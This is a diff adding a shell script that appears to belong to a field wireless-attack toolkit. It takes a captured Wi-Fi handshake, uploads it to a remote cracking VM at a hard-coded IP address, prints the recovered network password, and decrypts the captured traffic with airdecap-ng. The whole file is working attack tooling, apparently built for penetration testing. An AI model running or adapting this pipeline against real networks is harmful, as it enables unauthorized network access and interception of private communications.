@@ -1,0 +1,88 @@
+#!/bin/sh
+# Crack and decrypt a capture on the FieldStation VM (ddk-lane, full toolset).
+# Usage: ddk-vm-crack JOB_ID BSSID SSID ARTIFACT_DIR
+set -eu
+job="$1"
+bssid="$2"
+ssid="$3"
+artifact="$4"
+[ "$bssid" = "@EMPTY@" ] && bssid=""
+[ "$ssid" = "@EMPTY@" ] && ssid=""
+case "$artifact" in *.pcap) decrypted="$artifact" ;; *) decrypted="$artifact/decrypted.pcap" ;; esac
+
+capture="/overlay/ddk-field-console/artifacts/$job/wireless.pcap"
+[ -f "$capture" ] || capture="/tmp/ddk/jobs/$job/wireless.pcap"
+if [ ! -f "$capture" ]; then
+	printf 'Capture not found for %s\n' "$job"
+	exit 1
+fi
+
+verdict=""
+for candidate in "/overlay/ddk-field-console/artifacts/$job/handshake.txt" "/tmp/ddk/jobs/$job/handshake.txt"; do
+	if [ -f "$candidate" ]; then verdict="$candidate"; break; fi
+done
+if [ -n "$verdict" ]; then
+	[ -n "$ssid" ] || ssid="$(sed -n 's/^ssid:[[:space:]]*//p' "$verdict" | head -n 1)"
+	[ -n "$bssid" ] || bssid="$(sed -n 's/^bssid:[[:space:]]*//p' "$verdict" | head -n 1)"
+fi
+
+base="$(cat /etc/ddk-lane.url 2>/dev/null || true)"
+[ -n "$base" ] || base="http://100.85.143.33:8731"
+token="$(cat /etc/ddk-lane.token 2>/dev/null || true)"
+name="vm-$(printf '%s' "$job" | tr -cd 'A-Za-z0-9_.-')"
+
+printf 'Capture: %s\n' "$capture"
+printf 'Cracking on the FieldStation VM (%s)\n' "$base"
+body="$(python3 - "$capture" "$base/v1/crack?name=$name" "$token" <<'PY'
+import sys, urllib.request
+path, url, token = sys.argv[1], sys.argv[2], sys.argv[3]
+data = open(path, "rb").read()
+req = urllib.request.Request(url, data=data, method="POST")
+if token:
+    req.add_header("X-DDK-Lane-Token", token.strip())
+try:
+    with urllib.request.urlopen(req, timeout=280) as resp:
+        sys.stdout.write(resp.read().decode("utf-8", "replace"))
+except Exception as exc:
+    sys.stdout.write('{"state":"unreachable","error":"%s"}' % str(exc).replace('"', "'")[:200])
+PY
+)"
+printf '%s\n' "$body" | python3 -c '
+import json, sys
+raw = sys.stdin.read()
+try:
+    d = json.loads(raw)
+except Exception:
+    print("VM answer was not JSON: " + raw[:200]); sys.exit(0)
+print("state: %s" % d.get("state"))
+if d.get("wordlists"):
+    print("wordlists: %s" % ", ".join(d.get("wordlists") or []))
+if d.get("essid_list"):
+    print("essid_list: %s (%s bytes)" % (d.get("essid_list"), d.get("essid_list_bytes")))
+if d.get("error"):
+    print("error: %s" % d.get("error"))
+if d.get("password"):
+    print("PASSWORD: %s" % d.get("password"))
+'
+key="$(printf '%s\n' "$body" | python3 -c '
+import json, sys
+try:
+    d = json.loads(sys.stdin.read())
+except Exception:
+    sys.exit(0)
+print(d.get("password") or "")
+')"
+if [ -z "$key" ]; then
+	printf '\nNo password found on the VM. The capture is kept and can be exported.\n'
+	exit 0
+fi
+if airdecap-ng -p "$key" ${ssid:+-e "$ssid"} -o "$decrypted" "$capture" 2>&1; then
+	if [ -f "$decrypted" ] && [ "$(wc -c < "$decrypted")" -le 24 ]; then
+		rm -f "$decrypted"
+		printf 'No encrypted data frames in this capture; nothing to decrypt.\n'
+	else
+		printf 'Decrypted capture: %s\n' "$decrypted"
+	fi
+else
+	printf 'Decryption failed; the capture is kept and can be exported.\n'
+fi
